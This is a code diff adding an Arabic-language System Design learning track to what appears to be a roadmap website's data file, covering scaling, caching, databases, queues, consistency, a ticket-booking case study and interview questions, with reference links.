@@ -156,6 +156,15 @@ const TOOLS_BASIC = ['calculator', 'converter', 'percentage', 'datetime', 'digit
             L('roadmap.sh', 'https://roadmap.sh/'),
             L('NeetCode', 'https://www.neetcode.io/'))
         ]
+      },
+      {
+        title: 'بعد الأساس: مسارات متقدمة',
+        note: 'الأساس واحد، وبعده كل واحد يختار العمق اللي محتاجه في شغله.',
+        steps: [
+          S('تصميم الأنظمة (System Design)', 'لما المشروع يكبر ويبقى عليه مستخدمين كتير، السؤال بيتغير: إزاي أقسّمه وأوسّعه وأحميه من الأعطال؟ ده مسار كامل جوه الموقع: Scaling، كاش، قواعد بيانات، طوابير، وكيس ستادي حقيقي.',
+            'شهرين لـ ٤ شهور',
+            L('افتح مسار تصميم الأنظمة ←', '#/f/sysdesign/roadmap'))
+        ]
       }
     ]
   };
@@ -1035,6 +1044,312 @@ const TOOLS_BASIC = ['calculator', 'converter', 'percentage', 'datetime', 'digit
             L('Postman Academy', 'https://academy.postman.com/'))
         ]
       }
+    ]
+  };
+
+  /* ============================================================
+     11) تصميم الأنظمة (System Design)
+     ============================================================ */
+  const sysdesign = {
+    id: 'sysdesign',
+    name: 'تصميم الأنظمة',
+    en: 'System Design',
+    icon: 'route',
+    tagline: 'من رحلة الطلب من المتصفح للسيرفر لحد نظام بيستحمل ملايين المستخدمين — بمقاييس وكيس ستادي حقيقي.',
+    level: 'بعد أساسيات الباك إند',
+    duration: 'من ٣ لـ ٥ شهور',
+    tools: ['calculator', 'json', 'datetime', 'percentage'],
+    templates: ['project-plan', 'api-spec', 'readme'],
+    featured: { id: 'hxBMAIbAb-c', title: 'System Design fundamentals — تيك بودكاست بالعربي', channel: 'Ahmed Elemam - أحمد الإمام' },
+    phases: [
+      {
+        title: 'الأساسيات: النظام الموزّع ورحلة الطلب',
+        note: 'قبل أي رسم معماري: تفهم الطلب بيمشي إزاي، وإيه اللي بيبطّأ النظام فعلًا.',
+        steps: [
+          S('إيه هو النظام الموزّع', 'أكتر من جهاز أو خدمة بيشتغلوا مع بعض ويظهروا للمستخدم كأنهم نظام واحد. المكسب: توسّع وتحمل أعطال. التمن: تعقيد، شبكة، واتساق. كل حاجة بعد كده مبنية على المقايضة دي.',
+            'أسبوع',
+            L('System Design Primer', 'https://github.com/donnemartin/system-design-primer'),
+            L('Microservices بالعربي — Ahmed Elemam', 'https://www.youtube.com/playlist?list=PLTRDUPO2OmIk6EIOzIe1UReTxD8PMrE1e')),
+          S('رحلة الطلب: من المتصفح للسيرفر', 'DNS بيحوّل الاسم لـ IP، اتصال TCP و TLS، ممكن CDN يرد قبل السيرفر، load balancer يوزّع، التطبيق يقرأ من الكاش أو قاعدة البيانات، والرد يرجع. أي بطء في الصورة دي بيتقاس بالخطوات مش بالإحساس.',
+            'أسبوع',
+            L('MDN: How the web works', 'https://developer.mozilla.org/en-US/docs/Learn_web_development/Getting_started/Web_standards/How_the_web_works'),
+            L('Cloudflare DNS docs', 'https://developers.cloudflare.com/dns/')),
+          S('الأرقام اللي لازم تكون في دمك', 'قراءة من الرام حوالي 100 نانوثانية، من SSD حوالي 100 ميكروثانية، رحلة شبكة جوه نفس الداتا سنتر نص مللي، ورحلة عبر القارات حوالي 150 مللي. الأرقام دي هي اللي بتخليك تختار كاش أو طابور أو نسخة قريبة من المستخدم.',
+            'يومين',
+            L('Latency numbers every programmer should know', 'https://gist.github.com/jboner/2841832'),
+            L('نفس الأرقام سنة بسنة (تفاعلي)', 'https://colin-scott.github.io/personal_website/research/interactive_latency.html')),
+          S('Latency و Throughput و p99', 'اللاتنسي وقت الطلب الواحد، والثروبوت عدد الطلبات في الثانية. الرقم المهم مش المتوسط: p95 و p99 هما اللي بيوروك الـ 1% اللي بيعملوا زحمة الشكاوى.',
+            'أسبوع',
+            L('Google SRE Workbook: Monitoring', 'https://sre.google/workbook/monitoring/')),
+          S('المتطلبات والتقدير السريع', 'قبل ما ترسم: المتطلبات الوظيفية وغير الوظيفية، وبعدها تقدير سريع (عدد المستخدمين، الطلبات في الثانية، حجم البيانات). التقدير مش دقة، هو اللي بيمنعك من تصميم غلط من الأول.',
+            'أسبوع',
+            L('System Design Primer: Back-of-the-envelope', 'https://github.com/donnemartin/system-design-primer#back-of-the-envelope-calculations'))
+        ]
+      },
+      {
+        title: 'Scaling: التوسع',
+        note: 'التوسع مش سيرفرات أكتر. التوسع إنك تعرف الاختناق فين وتوسّعه.',
+        steps: [
+          S('Vertical vs Horizontal', 'رأسي: سيرفر أقوى، بس ليه سقف وسعره بيقفز. أفقي: سيرفرات أكتر ورا load balancer. الأفقي هو اللي بيستحمل النمو، بس شرطه إن التطبيق يبقى stateless.',
+            'أسبوع',
+            L('System Design Primer: Scaling', 'https://github.com/donnemartin/system-design-primer#scaling')),
+          S('Stateless والجلسات', 'متخزّنش الجلسة في ذاكرة السيرفر، وإلا أي سيرفر تاني مش هيعرف المستخدم. الجلسة تروح Redis أو تبقى JWT، والملفات تروح object storage.',
+            'أسبوع',
+            L('The Twelve-Factor App', 'https://12factor.net/')),
+          S('الاختناق بيتقاس مش بيتخمّن', 'اختبر حمل وشوف الأرقام: المعالج ولا قاعدة البيانات ولا الشبكة ولا قفل؟ أغلب الأنظمة بتتخنق من قاعدة البيانات أو من استعلام بطيء، مش من السيرفر نفسه.',
+            'أسبوعين',
+            L('High Scalability', 'https://highscalability.com/'),
+            L('System Design Primer: Performance vs scalability', 'https://github.com/donnemartin/system-design-primer#performance-vs-scalability')),
+          S('Auto scaling و Health checks', 'بتزود نسخ حسب مقياس (معالج، طول الطابور، عدد الطلبات)، وبتشيل النسخة اللي مش صحية. من غير health check، الـ load balancer هيبعت طلبات لسيرفر ميت.',
+            'أسبوع',
+            L('AWS Application Auto Scaling', 'https://aws.amazon.com/autoscaling/'))
+        ]
+      },
+      {
+        title: 'Load Balancing: توزيع الحمل',
+        note: 'الـ load balancer أول باب للنظام، وأول مكان بيتحل فيه التعافي من عطل سيرفر.',
+        steps: [
+          S('L4 و L7', 'L4 بيوزّع على مستوى TCP و UDP بسرعة ومن غير ما يفهم الطلب. L7 بيفهم HTTP: المسار والهيدر والكوكي، فبيوزّع بذكاء وبيدعم الجلسات الثابتة (sticky sessions).',
+            'أسبوع',
+            L('Nginx: What is load balancing?', 'https://www.nginx.com/resources/glossary/load-balancing/'),
+            L('موازنة الأحمال — AWS بالعربي', 'https://aws.amazon.com/ar/what-is/load-balancing/')),
+          S('خوارزميات التوزيع', 'Round robin، least connections، IP hash، وweighted. لو السيرفرات مش متساوية الوزن بيفرق. وconsistent hashing بيخلي إضافة أو شيل سيرفر مايعيدش توزيع كل حاجة من الأول.',
+            'أسبوع',
+            L('Consistent Hashing — Tom White', 'https://tom-e-white.com/2007/11/consistent-hashing.html')),
+          S('Health checks و failover', 'فحص دوري: السيرفر اللي ماردش في وقت محدد يتشال من التوزيع، ويرجع لما يبقى سليم. من غير كده العطل بيظهر للمستخدم على شكل بطء.',
+            'أسبوع',
+            L('HAProxy Configuration Manual', 'https://docs.haproxy.org/2.8/configuration.html'),
+            L('مقدمة إلى HAProxy — أكاديمية حسوب', 'https://academy.hsoub.com/devops/servers/%D9%85%D9%82%D8%AF%D9%91%D9%85%D8%A9-%D8%A5%D9%84%D9%89-haproxy-%D9%88%D9%85%D8%A8%D8%A7%D8%AF%D8%A6-%D9%85%D9%88%D8%A7%D8%B2%D9%86%D8%A9-%D8%A7%D9%84%D8%AD%D9%85%D9%84-load-balancing-r41/')),
+          S('DNS و CDN كطبقة توزيع', 'DNS يقدر يوزّع على مناطق (geo routing)، والـ CDN بيخلي الرد ييجي من مكان قريب من المستخدم. الاتنين بيقللوا الحمل على الأصل قبل ما الطلب يوصله.',
+            'أسبوع',
+            L('Cloudflare DNS docs', 'https://developers.cloudflare.com/dns/'),
+            L('roadmap.sh: System Design', 'https://roadmap.sh/system-design'))
+        ]
+      },
+      {
+        title: 'Caching: الكاش',
+        note: 'أسرع رد هو اللي مطلعش من عندك أصلًا. الكاش أكبر مكسب أداء وأكبر مصدر بيانات قديمة.',
+        steps: [
+          S('الكاش فين؟', 'متصفح، CDN، طبقة تطبيق (Redis أو Memcached)، وقاعدة البيانات نفسها (buffer pool). كل طبقة بتوفر وقت مختلف، والصح إنك تعرف إنت محتاج أنهي واحدة.',
+            'أسبوع',
+            L('Redis Docs', 'https://redis.io/docs/latest/'),
+            L('ما هي تقنية Redis؟ — أكاديمية حسوب', 'https://academy.hsoub.com/devops/servers/databases/redis/%D9%85%D8%A7-%D9%87%D9%8A-%D8%AA%D9%82%D9%86%D9%8A%D8%A9-redis%D8%9F-r668/')),
+          S('أنماط الكاش', 'Cache-aside (الأشهر): التطبيق يسأل الكاش، لو مفيش يجيب من الداتابيز ويحط. Write-through بيكتب في الاتنين مع بعض. Write-behind بيأجل الكتابة (أسرع وأخطر).',
+            'أسبوعين',
+            L('Redis: Coding patterns', 'https://redis.io/docs/latest/develop/clients/patterns/'),
+            L('HTTP caching — MDN', 'https://developer.mozilla.org/en-US/docs/Web/HTTP/Caching')),
+          S('TTL والإبطال والـ stampede', 'TTL بسيط ومضمون التأخير، والإبطال المباشر أدق وأصعب. لما الكاش يقع أو ينتهي في نفس اللحظة كل الطلبات تروح للداتابيز (thundering herd) — الحل قفل على المفتاح وعشوائية بسيطة في الـ TTL.',
+            'أسبوع',
+            L('Key eviction — Redis Docs', 'https://redis.io/docs/latest/develop/reference/eviction/'),
+            L('HTTP caching — MDN', 'https://developer.mozilla.org/en-US/docs/Web/HTTP/Caching')),
+          S('Redis عمليًا', 'مفاتيح واضحة، TTL لكل مفتاح، وسياسة إخراج (LRU أو LFU) لما الذاكرة تتملى. خزّن JSON صغير مش كائنات ضخمة، وقيس نسبة الإصابات (hit rate) قبل ما تقول الكاش شغال.',
+            'أسبوعين',
+            L('Redis Docs', 'https://redis.io/docs/latest/'))
+        ]
+      },
+      {
+        title: 'Databases: قواعد البيانات',
+        note: 'قرارات قواعد البيانات بتتعب فيها بعد سنين. افهم الفرق قبل ما تختار.',
+        steps: [
+          S('SQL vs NoSQL', 'SQL: علاقات وtransactions وACID، وقوي في الاستعلامات المركّبة. NoSQL: مرونة في شكل البيانات وتوسّع أفقي، بس بتضحّي بعلاقات واتساق. اختار على حسب نمط الوصول مش على حسب الترند.',
+            'أسبوعين',
+            L('System Design Primer: Database', 'https://github.com/donnemartin/system-design-primer#database'),
+            L('PostgreSQL Documentation', 'https://www.postgresql.org/docs/current/')),
+          S('الفهارس (Indexes)', 'الفهرس بيقلل قراءة الصفوف بسرعة، وتمنه كتابة أبطأ ومساحة أكبر. اقرأ خطة التنفيذ (EXPLAIN) قبل ما تضيف أي فهرس، وبعدها شوف الفرق في الأرقام.',
+            'أسبوعين',
+            L('Use The Index, Luke!', 'https://use-the-index-luke.com/'),
+            L('PostgreSQL: Indexes', 'https://www.postgresql.org/docs/current/indexes.html')),
+          S('النسخ (Replication) و read replicas', 'نسخة أساسية للكتابة ونسخ للقراءة. بتوسّع القراءة، بس بتجيب replication lag: قارئ ممكن يشوف بيانات قديمة. الحل إن القراءة اللي لازم تكون محدثة تروح للأساسي.',
+            'أسبوعين',
+            L('PostgreSQL: High Availability', 'https://www.postgresql.org/docs/current/high-availability.html'),
+            L('System Design Primer: Replication', 'https://github.com/donnemartin/system-design-primer#replication')),
+          S('Sharding و Partitioning', 'تقسيم البيانات على أكتر من سيرفر: hash على مفتاح (توزيع متساوي) أو range (استعلامات نطاق). اختيار مفتاح الشاردنج أهم قرار: مفتاح غلط = hot partition وسيرفر شايل كل الحمل.',
+            'أسبوعين',
+            L('تجزئة قاعدة البيانات — AWS بالعربي', 'https://aws.amazon.com/ar/what-is/database-sharding/'),
+            L('MongoDB: Sharding', 'https://www.mongodb.com/docs/manual/sharding/')),
+          S('الاتصالات و N+1', 'كل اتصال داتابيز ليه تمن. استخدم connection pool واقفل الاتصال. وN+1 query أشهر سبب لبطء صفحة: استعلام للستة واستعلام لكل عنصر جواها.',
+            'أسبوع',
+            L('PgBouncer', 'https://www.pgbouncer.org/'))
+        ]
+      },
+      {
+        title: 'Message Queues: الطوابير والمعالجة غير المتزامنة',
+        note: 'أي شغل مش لازم يخلص قبل ما ترد على المستخدم، مكانه طابور.',
+        steps: [
+          S('ليه طابور أصلًا', 'الطابور بيفصل المنتج عن المستهلك: الرد بيبقى سريع، والشغل التقيل بيتعمل في الخلفية، والزحمة بتتمتص بدل ما تضرب قاعدة البيانات مرة واحدة.',
+            'أسبوع',
+            L('Amazon SQS', 'https://aws.amazon.com/sqs/'),
+            L('RabbitMQ Tutorials', 'https://www.rabbitmq.com/tutorials')),
+          S('Kafka و RabbitMQ و SQS', 'Kafka: لوج موزّع بيحتفظ بالرسائل ويسمح بأكتر من قارئ، مناسب لكم كبير من الأحداث. RabbitMQ: طابور بتوجيه مرن. SQS: بسيط ومُدار على AWS.',
+            'أسبوعين',
+            L('Kafka: Introduction', 'https://kafka.apache.org/intro'),
+            L('Kafka Documentation', 'https://kafka.apache.org/documentation/')),
+          S('التسليم مرة واحدة مش مضمون', 'at-most-once ممكن يضيّع، at-least-once ممكن يكرر. عشان كده المستهلك لازم يبقى idempotent: بيتحقق من مفتاح العملية قبل ما ينفذها، فالتكرار مايعملش أثر مرتين.',
+            'أسبوع',
+            L('Kafka: Delivery semantics', 'https://kafka.apache.org/documentation/#semantics')),
+          S('Retries و DLQ و backpressure', 'فشل مؤقت = إعادة بمهلة متزايدة. فشل متكرر = رسالة تروح dead-letter queue للفحص. ولما الطابور يطول، بتوقف السحب أو تزود مستهلكين، مش ترمي شغل.',
+            'أسبوع',
+            L('AWS: Timeouts, retries, and backoff with jitter', 'https://aws.amazon.com/builders-library/timeouts-retries-and-backoff-with-jitter/'),
+            L('AWS Builders Library', 'https://aws.amazon.com/builders-library/'))
+        ]
+      },
+      {
+        title: 'Consistency: الاتساق والتوافق',
+        note: 'مفيش نظام موزّع بياخد كل حاجة. لازم تختار إيه اللي يستحمل التأخير.',
+        steps: [
+          S('CAP و PACELC', 'عند انقسام الشبكة تختار: اتساق (ترفض الرد) أو توفر (ترد ببيانات ممكن تكون قديمة). PACELC بيوسّعها: حتى من غير انقسام، فيه مقايضة بين اللاتنسي والاتساق.',
+            'أسبوع',
+            L('Jepsen: Consistency models', 'https://jepsen.io/consistency'),
+            L('Designing Data-Intensive Applications', 'https://dataintensive.net/')),
+          S('Strong vs Eventual', 'قوي: أي قراءة بترجع آخر كتابة (أغلى وأبطأ). نهائي: بترجع في وقت ما (أرخص وأسرع). معظم الأنظمة بتختار حسب الشاشة: رصيد البنك قوي، عدد اللايكات نهائي.',
+            'أسبوع',
+            L('System Design Primer: Consistency', 'https://github.com/donnemartin/system-design-primer#consistency')),
+          S('Quorum: R + W > N', 'لو عندك N نسخ، وقرأت من R وكتبت في W بحيث R+W أكبر من N، كل قراءة هتشوف آخر كتابة على الأقل. الـ quorum بيوازن بين السرعة والاتساق.',
+            'أسبوع',
+            L('Amazon Dynamo paper (PDF)', 'https://www.allthingsdistributed.com/files/amazon-dynamo-sosp2007.pdf')),
+          S('2PC و Saga', '2PC بيضمن الذرية بس بيقفل وبيفشل لو المنسّق وقع. Saga بتقسّم العملية لخطوات مع تعويض (compensation) لكل خطوة فاشلة، وهي أشهر حل جوه الميكروسيرفس.',
+            'أسبوع',
+            L('Pattern: Saga — microservices.io', 'https://microservices.io/patterns/data/saga.html'),
+            L('Catalog of Patterns of Distributed Systems', 'https://martinfowler.com/articles/patterns-of-distributed-systems/')),
+          S('الأقفال الموزّعة', 'قفل في Redis بـ TTL حل شائع، بس مش ضمان مطلق (ساعة السيرفر، تعليق العملية). اقرأ النقد قبل ما تعتمد عليه في حاجة مالية.',
+            'أسبوع',
+            L('Martin Kleppmann: How to do distributed locking', 'https://martin.kleppmann.com/2016/02/08/how-to-do-distributed-locking.html'),
+            L('Redis: Distributed locks', 'https://redis.io/docs/latest/develop/use/patterns/distributed-locks/'))
+        ]
+      },
+      {
+        title: 'Rate Limiting و Idempotency',
+        note: 'الاتنين بيحموا النظام من نفسه: من الزحمة، ومن التكرار.',
+        steps: [
+          S('خوارزميات الحد', 'Token bucket (بيسمح بدفعة قصيرة)، leaky bucket (معدل ثابت)، fixed window (بسيطة وفيها ثغرة على الحافة)، sliding window (أدق وأغلى).',
+            'أسبوع',
+            L('Cloudflare: Rate limiting best practices', 'https://developers.cloudflare.com/waf/rate-limiting-rules/best-practices/')),
+          S('Rate limiter موزّع', 'العدّاد لازم يبقى في مكان واحد (Redis) ويزود وينقص في عملية واحدة (INCR مع EXPIRE أو Lua script) عشان سيرفرين مايعدّوش نفس الطلب مرتين.',
+            'أسبوع',
+            L('Redis: INCR', 'https://redis.io/docs/latest/commands/incr/')),
+          S('Idempotency keys', 'العميل بيبعت مفتاح فريد مع الطلب. السيرفر بيسجل المفتاح ونتيجته، فلو الطلب اتكرر (retry أو الشبكة قطعت) بيرجع نفس النتيجة بدل ما ينفذ تاني. ده اللي بيمنع خصم مرتين.',
+            'أسبوع',
+            L('Stripe: Idempotent requests', 'https://docs.stripe.com/api/idempotent_requests')),
+          S('Timeouts و backoff و jitter', 'كل نداء لازم يكون ليه timeout. الإعادة بتبقى بفاصل متزايد (exponential) مع عشوائية (jitter) عشان كل العملاء مايرجعوش في نفس اللحظة. من غير كده إعادة المحاولة بتبقى هجوم.',
+            'أسبوع',
+            L('AWS: Timeouts, retries, and backoff with jitter', 'https://aws.amazon.com/builders-library/timeouts-retries-and-backoff-with-jitter/'))
+        ]
+      },
+      {
+        title: 'Monitoring و Observability',
+        note: 'النظام اللي مش شايفه، مش هتعرف تصلحه.',
+        steps: [
+          S('مقاييس ولوجات وتتبّع', 'Metrics: أرقام مجمّعة (طلبات، أخطاء، زمن). Logs: تفاصيل حدث واحد. Traces: مسار طلب واحد عبر الخدمات. التلاتة مع بعض هم اللي بيجاوبوا: إيه حصل وفين.',
+            'أسبوعين',
+            L('OpenTelemetry: What is OpenTelemetry?', 'https://opentelemetry.io/docs/what-is-opentelemetry/'),
+            L('Prometheus: Overview', 'https://prometheus.io/docs/introduction/overview/')),
+          S('SLI و SLO و SLA', 'SLI مقياس (نسبة نجاح الطلبات)، SLO هدف داخلي (99.9% في الشهر)، SLA وعد تعاقدي بغرامة. الـ error budget هو المساحة اللي مسموح تخسرها قبل ما توقف ميزات وتصلح.',
+            'أسبوع',
+            L('Google SRE Book', 'https://sre.google/sre-book/table-of-contents/'),
+            L('Google SRE Workbook', 'https://sre.google/workbook/table-of-contents/')),
+          S('p95 و p99 وليه المتوسط بيكدب', 'المتوسط بيخفي اللي بيعاني. لو p99 عندك 3 ثواني، 1% من المستخدمين بيشوفوا نظام تاني خالص — وأغلبهم هيسيبوا الموقع.',
+            'أسبوع',
+            L('Google SRE Workbook: Monitoring', 'https://sre.google/workbook/monitoring/')),
+          S('تنبيهات بتفيد', 'نبّه على أعراض المستخدم (نسبة الأخطاء، زمن الاستجابة) مش على كل مقياس. وكل تنبيه ليه runbook: إيه اللي تعمله بالظبط لما يقوم.',
+            'أسبوع',
+            L('Grafana Docs', 'https://grafana.com/docs/grafana/latest/'),
+            L('SRE Book: Table of contents', 'https://sre.google/sre-book/table-of-contents/'))
+        ]
+      },
+      {
+        title: 'كيس ستادي: تذكرتي — حجز تذاكر',
+        note: 'مباراة كبيرة: ملايين داخلين في نفس الدقيقة ومقاعد محدودة. هنا كل مفاهيم المسار بتتجمع في نظام واحد.',
+        steps: [
+          S('المشكلة والأرقام', 'افترض 60 ألف مقعد و5 مليون مستخدم بيدخلوا في 10 دقايق. القراءة (شوف المتاح) أعلى بكتير من الكتابة (احجز). التصميم بيبدأ من الأرقام دي، مش من الرسم.',
+            'يوم',
+            L('تذكرتي — Tazkarti', 'https://www.tazkarti.com/')),
+          S('غرفة الانتظار الافتراضية (Virtual Waiting Room)', 'بدل ما كل الناس تضرب على نظام الحجز، بتتحط في طابور وبتاخد token للدخول بمعدل النظام يقدر عليه. اللي برة الطابور بيشوف صفحة انتظار، واللي جوه عنده وقت محدود يحجز فيه.',
+            'أسبوع',
+            L('Cloudflare Waiting Room Docs', 'https://developers.cloudflare.com/waiting-room/')),
+          S('منع بيع نفس التذكرة مرتين', 'المقعد بيتحجز مؤقتًا (hold) لمدة دقايق في transaction واحدة، ومعاها قيد فريد في الداتابيز على (المقعد، المباراة) عشان أي محاولة تانية تفشل. الـ hold بينتهي لو الدفع ماحصلش والمقعد يرجع للمتاح.',
+            'أسبوعين',
+            L('PostgreSQL: Indexes (unique)', 'https://www.postgresql.org/docs/current/indexes.html'),
+            L('Stripe: Idempotent requests', 'https://docs.stripe.com/api/idempotent_requests')),
+          S('الدفع والـ Timeouts', 'بوابة الدفع ممكن تتأخر أو الشبكة تقطع بعد الخصم. الحل: idempotency key لكل عملية، webhook لتأكيد الدفع، وحالة (قيد التأكيد) مع مهمة تسوية (reconciliation) بتراجع الحالات المعلقة وتفرّق بين فشل حقيقي ونجاح اتأخر.',
+            'أسبوعين',
+            L('Stripe: Idempotent requests', 'https://docs.stripe.com/api/idempotent_requests'),
+            L('AWS: Timeouts, retries, and backoff with jitter', 'https://aws.amazon.com/builders-library/timeouts-retries-and-backoff-with-jitter/')),
+          S('القراءة والكتابة والتوسع', 'إتاحة المقاعد بتتحسب مقدمًا وتتقرأ من كاش أو نسخة قراءة، والكتابة (الحجز) بتروح للأساسي بس. والحمل بيتوزّع على مباريات مختلفة بمفاتيح مختلفة عشان مباراة واحدة ما تقفلش النظام كله.',
+            'أسبوع',
+            L('System Design Primer', 'https://github.com/donnemartin/system-design-primer')),
+          S('المراقبة أثناء البيع', 'لو المباراة بدأت والطابور لسه طويل، المشكلة في معدل الدخول مش في السيرفرات. راقب: طول الطابور، معدل نجاح الدفع، مدة الـ hold، والأخطاء في كل خطوة.',
+            'أسبوع',
+            L('Google SRE Workbook: Monitoring', 'https://sre.google/workbook/monitoring/'))
+        ]
+      },
+      {
+        title: 'كيس ستاديز لأنظمة معروفة',
+        note: 'أشهر أسئلة المقابلات، بمخطط قصير لكل واحدة.',
+        steps: [
+          S('مختصر الروابط (URL Shortener)', 'توليد مفتاح قصير (Base62 على عدّاد موزّع أو hash)، تخزين (short → long) في KV، وكاش على الـ redirect. القراءة عالية جدًا والكتابة قليلة.',
+            'أسبوع',
+            L('System Design Primer: Real world systems', 'https://github.com/donnemartin/system-design-primer#real-world-systems'),
+            L('ByteByteGo: System Design 101', 'https://github.com/ByteByteGoHq/system-design-101')),
+          S('الفيد (Timeline)', 'Fan-out on write: بتكتب في فيد كل متابع (قراءة سريعة وكتابة تقيلة للمشاهير). Fan-out on read: بتجمع وقت الطلب (كتابة خفيفة وقراءة تقيلة). الحل الهجين: عادي على الكتابة، ومشاهير على القراءة.',
+            'أسبوع',
+            L('ByteByteGo: System Design 101', 'https://github.com/ByteByteGoHq/system-design-101'),
+            L('High Scalability', 'https://highscalability.com/')),
+          S('شات (WhatsApp)', 'لكل مستخدم طابور رسائل، والترتيب بيتحدد بترقيم متزايد، وإيصالات التسليم والقراءة أحداث منفصلة. اتصال مستمر (WebSocket) بدل polling كل ثانية.',
+            'أسبوع',
+            L('System Design Primer', 'https://github.com/donnemartin/system-design-primer')),
+          S('يوتيوب', 'رفع مقسّم لأجزاء (chunked upload) → طابور ترميز (transcoding) لصيغ ومقاسات مختلفة → تخزين على object storage → توصيل من CDN. الفيديو نفسه مش بيتخزن في الداتابيز.',
+            'أسبوع',
+            L('System Design Primer', 'https://github.com/donnemartin/system-design-primer')),
+          S('أوبر (مطابقة)', 'موقع السواق بيتحدث باستمرار في فهرس جغرافي (geohash أو H3)، والطلب بيدور على أقرب السواق في الخلايا المجاورة، والمطابقة بتتم في خدمة منفصلة بتقفل السواق للطلب.',
+            'أسبوع',
+            L('ByteByteGo: System Design 101', 'https://github.com/ByteByteGoHq/system-design-101'))
+        ]
+      },
+      {
+        title: 'أسئلة المقابلات',
+        note: 'إجابات مختصرة: الفكرة في سطرين، وبعدها المقايضة. في المقابلة الكلام عن المقايضة هو اللي بيتقيس.',
+        steps: [
+          S('إزاي تجاوب سؤال System Design؟', 'الترتيب اللي بيشتغل: المتطلبات (وظيفية وغير وظيفية) → تقدير الأرقام → رسم عالي المستوى → تعمّق في مكوّن أو اتنين → نقاط الاختناق والتحسين. متبدأش بالتفاصيل قبل ما تفهم السؤال.',
+            'يوم',
+            L('System Design Interview: A Step-By-Step Guide — ByteByteGo', 'https://www.youtube.com/watch?v=i7twT3x5yv8'),
+            L('System Design Primer: How to approach', 'https://github.com/donnemartin/system-design-primer#how-to-approach-a-system-design-interview-question')),
+          S('إيه الفرق بين SQL و NoSQL وإمتى تختار؟', 'SQL لما العلاقات والـ transactions والاتساق مهمين (فلوس، حجوزات، مخزون). NoSQL لما الشكل مرن والكتابة كتير والتوسع الأفقي أهم (لوجات، أحداث، كاش، كتالوج). والإجابة الأقوى إنك تشرح نمط الوصول بتاعك.',
+            'يوم',
+            L('System Design Primer: Database', 'https://github.com/donnemartin/system-design-primer#database')),
+          S('إزاي تختار مفتاح Sharding؟', 'اختار مفتاح بيوزّع بالتساوي وبيظهر في أغلب الاستعلامات (user_id مثلًا). مفتاح زي التاريخ أو الدولة بيعمل hot partition. ولو محتاج استعلامات بمفتاح تاني، الحل فهرس ثانوي أو جدول إضافي.',
+            'يوم',
+            L('تجزئة قاعدة البيانات — AWS بالعربي', 'https://aws.amazon.com/ar/what-is/database-sharding/')),
+          S('إزاي تمنع إن عملية تتكرر مرتين؟', 'Idempotency key من العميل + تسجيل المفتاح ونتيجته في الداتابيز قبل التنفيذ. أي retry بيرجع نفس النتيجة. ومعاها قيود فريدة في الداتابيز كخط دفاع أخير.',
+            'يوم',
+            L('Stripe: Idempotent requests', 'https://docs.stripe.com/api/idempotent_requests')),
+          S('إيه CAP وإيه اللي بتضحّي بيه؟', 'CAP: عند انقسام الشبكة تختار اتساق أو توفر. أغلب الأنظمة بتختار التوفر مع اتساق نهائي. PACELC بيضيف إنك حتى من غير انقسام بتقايض بين اللاتنسي والاتساق.',
+            'يوم',
+            L('Jepsen: Consistency models', 'https://jepsen.io/consistency')),
+          S('إزاي توزّع الحمل وليه consistent hashing؟', 'Load balancer بـ round robin أو least connections. consistent hashing بيقلل إعادة التوزيع لما سيرفر يدخل أو يخرج، وبيستخدم في الكاش الموزّع وقواعد البيانات المقسّمة.',
+            'يوم',
+            L('Consistent Hashing — Tom White', 'https://tom-e-white.com/2007/11/consistent-hashing.html')),
+          S('إزاي تتعامل مع رسالة في الطابور بتفشل؟', 'إعادة بمهلة متزايدة مع jitter، وبعد عدد محاولات محدد تروح dead-letter queue مع سبب الفشل. والمستهلك idempotent عشان التكرار مايعملش أثر مرتين.',
+            'يوم',
+            L('AWS: Timeouts, retries, and backoff with jitter', 'https://aws.amazon.com/builders-library/timeouts-retries-and-backoff-with-jitter/')),
+          S('إزاي تقيس صحة النظام؟', 'SLI زي نسبة الطلبات الناجحة وزمن p99، وSLO هدف واضح، وتنبيهات على أعراض المستخدم مش على كل مقياس. والـ error budget بيحدد إمتى توقف ميزات وتصلح.',
+            'يوم',
+            L('Google SRE Book', 'https://sre.google/sre-book/table-of-contents/')),
+          S('إزاي تعمل deploy من غير downtime؟', 'نسخ جديدة جنب القديمة (blue-green)، أو نشر تدريجي لنسبة صغيرة (canary) مع مراقبة الأخطاء، وقدرة ترجع للنسخة القديمة في دقايق. وقاعدة بيانات بتتغير في خطوات متوافقة مع النسختين.',
+            'يوم',
+            L('The Twelve-Factor App', 'https://12factor.net/')),
+          S('إزاي تختبر نظام موزّع؟', 'اختبار حمل على السيناريو الحقيقي (مش صفحة واحدة)، اختبار فشل متعمد (اقفل سيرفر، أبطئ الشبكة)، ومراقبة السلوك: هل النظام بيرجع لوحده ولا بيقع بالكامل؟',
+            'يوم',
+            L('High Scalability', 'https://highscalability.com/'),
+            L('AWS Builders Library', 'https://aws.amazon.com/builders-library/'))
+        ]
+      }
+    ],
+    creators: [
+      { name: 'Ahmed Elemam', ar: true, logo: 'https://yt3.googleusercontent.com/xvedLUq4XdCXh7tEYwR8j5vRywFAtsEm2buVV3YADEDH9sfRwa_DT9TqUeBLUQDt50TTA2cxDA=s128-c-k-c0x00ffffff-no-rj', links: [{ p: 'يوتيوب', u: 'https://www.youtube.com/@ahmdelemam' }], desc: 'أحمد الإمام: سلسلة System Design بالعربي، ومعاها Microservices وDevOps وحلقات Tech Podcast.' },
+      { name: 'ByteByteGo', ar: false, logo: 'https://yt3.googleusercontent.com/ZDRUyBUwc2WXZzvNKP9VS9myI6Mg2puQLaWyp4hibRu-owlsasZ3DVNGSQJwzO1IU-tqoMiGgdc=s128-c-k-c0x00ffffff-no-rj', links: [{ p: 'يوتيوب', u: 'https://www.youtube.com/@ByteByteGo' }], desc: 'شرح بالمخططات لكل مكوّنات الأنظمة الكبيرة، ومنهج مقابلات خطوة بخطوة.' },
+      { name: 'Gaurav Sen', ar: false, logo: 'https://yt3.googleusercontent.com/092CjcwduEsozsuvO-hcfwRA_uwytUAAAdXr6mZrFJH2xrI8hzBgvlMr9iQgL1SDf2UABnt4GA=s128-c-k-c0x00ffffff-no-rj', links: [{ p: 'يوتيوب', u: 'https://www.youtube.com/@gkcs' }], desc: 'أبسط شرح لمفاهيم تصميم الأنظمة، من الكاش والطوابير لحد كيس ستاديز كاملة.' },
